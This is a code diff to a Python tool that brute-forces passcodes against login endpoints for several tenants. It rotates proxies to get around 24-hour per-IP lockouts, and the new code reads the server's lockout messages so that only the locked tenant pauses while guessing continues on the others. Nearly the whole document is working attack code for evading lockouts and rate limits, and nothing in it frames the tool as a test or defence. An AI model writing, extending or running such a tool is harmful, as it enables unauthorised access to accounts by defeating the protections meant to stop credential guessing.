@@ -14,6 +14,8 @@ Features:
   - Classifies every response: MATCH / DENIED / LOCKED / RATE_LIMITED / ERROR
   - 24h lock is per (exit IP, tenant): the exit IP is banned for that tenant
     and the code is retried on another proxy (never marked as denied)
+  - 5m account lock is per tenant: only that tenant pauses, the others keep
+    running on the same workers
   - Dead proxies are culled on network errors (cooldown, then removal)
   - Proxy pool loaded from file; exit IPs read from the sibling .json when
     present so siblings behind one exit IP share the lock bookkeeping
@@ -31,6 +33,7 @@ Usage:
 import argparse
 import json
 import os
+import re
 import sys
 import threading
 import time
@@ -76,7 +79,8 @@ FINAL_RESULTS = "final_results.json"
 
 # ================= Shared state =================
 GUARD = threading.RLock()           # reentrant: pick_proxy -> proxy_available nesting
-LOCK_UNTIL = 0.0                    # monotonic deadline; only used for direct runs
+TENANT_LOCK_UNTIL = {}              # tenant key -> monotonic deadline (per-tenant locks)
+ACCOUNT_LOCK_FALLBACK = 300         # seconds when an account-lock message has no number
 NEXT_SLOT = 0.0                     # monotonic; global pacing scheduler
 STOP = threading.Event()            # set with --stop-on-match after a MATCH
 STATS = Counter()                   # outcome counters
@@ -169,22 +173,38 @@ def classify(status, body):
 
 
 def lock_kind(body):
-    """'ip' for the 24h per-(IP, tenant) lock, 'policy' for a policy lock, else None."""
+    """'account' for the 5m per-tenant login lock, 'ip' for the 24h per-(IP,
+    tenant) lock, 'policy' for any other 'locked' body, else None."""
     low = body.lower()
     if "locked" not in low:
         return None
-    return "ip" if "from this ip" in low else "policy"
+    if "from this ip" in low:
+        return "ip"
+    if "account is locked" in low:
+        return "account"
+    return "policy"
 
 
-def lock_seconds_from(headers):
-    """Use Retry-After if the server sends it, otherwise the known 24 hours."""
+_UNIT_SECONDS = {"second": 1, "minute": 60, "hour": 3600, "day": 86400}
+
+
+def lock_seconds(body, headers, kind):
+    """How long a lock lasts: from the message ('locked for N minutes'), else
+    Retry-After, else the per-kind default."""
+    match = re.search(r"locked for (\d+)\s*(second|minute|hour|day)", body.lower())
+    if match:
+        return int(match.group(1)) * _UNIT_SECONDS[match.group(2)]
     retry_after = headers.get("Retry-After")
     if retry_after:
         try:
-            return max(int(float(retry_after)), LOCK_24H)
+            return max(int(float(retry_after)), 1)
         except ValueError:
             pass
-    return LOCK_24H
+    if kind == "ip":
+        return LOCK_24H
+    if kind == "account":
+        return ACCOUNT_LOCK_FALLBACK
+    return 60
 
 
 def log_attempt(record):
@@ -213,11 +233,12 @@ def dump_shape_once(stage, status, body, headers, code, outcome, verbose):
     return True
 
 
-def wait_if_locked():
-    """Sleep until the global backoff (direct-connection lock) is over."""
+def wait_if_locked(tenant):
+    """Sleep until this tenant's lock deadline (account lock or direct-run
+    backoff) is over. Other tenants are unaffected."""
     while not STOP.is_set():
         with GUARD:
-            remaining = LOCK_UNTIL - time.monotonic()
+            remaining = TENANT_LOCK_UNTIL.get(tenant, 0.0) - time.monotonic()
         if remaining <= 0:
             return
         time.sleep(min(remaining, 1.0))
@@ -360,7 +381,9 @@ def exchange_code(target, code, proxy, args):
     if outcome == "DENIED":
         return "denied", None, "Invalid passcode", latency_ms
     if outcome == "LOCKED":
-        return "locked", None, lock_kind(body_text), latency_ms
+        kind = lock_kind(body_text)
+        secs = lock_seconds(body_text, response.headers, kind)
+        return "locked", None, (kind, secs), latency_ms
     if outcome == "RATE_LIMITED":
         return "rate", None, body_text[:120], latency_ms
     return "unexpected", None, f"HTTP {status} {body_text[:120]}", latency_ms
@@ -406,7 +429,7 @@ def validate_code(target, code, args):
     lock_rounds = 0
 
     while not STOP.is_set():
-        wait_if_locked()
+        wait_if_locked(target["tenant"])
         if STOP.is_set():
             return None
         wait_for_slot(args.interval)
@@ -437,18 +460,25 @@ def validate_code(target, code, args):
                     "status": 401, "message": "Invalid passcode"}
 
         if verdict == "locked":
-            kind = message  # lock_kind() result
+            kind, secs = message  # lock_kind() + lock_seconds() results
             if kind == "ip":
                 if proxy is not None:
-                    ban_exit_ip(proxy, target["tenant"])
+                    ban_exit_ip(proxy, target["tenant"], secs)
                 else:
                     # Direct connection locked for this tenant: retry hourly
                     # rather than sleeping the full 24h.
                     with GUARD:
-                        LOCK_UNTIL = max(LOCK_UNTIL, time.monotonic() + 3600)
+                        deadline = time.monotonic() + min(secs, 3600)
+                        if deadline > TENANT_LOCK_UNTIL.get(target["tenant"], 0.0):
+                            TENANT_LOCK_UNTIL[target["tenant"]] = deadline
             else:
+                # Per-tenant lock (5m account lock): pause only this tenant.
                 with GUARD:
-                    LOCK_UNTIL = max(LOCK_UNTIL, time.monotonic() + 60)
+                    deadline = time.monotonic() + secs
+                    if deadline > TENANT_LOCK_UNTIL.get(target["tenant"], 0.0):
+                        TENANT_LOCK_UNTIL[target["tenant"]] = deadline
+                        print(f"[{now_str()}] {target['name']}: server locked this "
+                              f"tenant for {secs // 60}m. Pausing this tenant only.")
             lock_rounds += 1
             if lock_rounds > LOCK_WAIT_ROUNDS:
                 return {"target": target["name"], "code": code, "outcome": "ERROR",
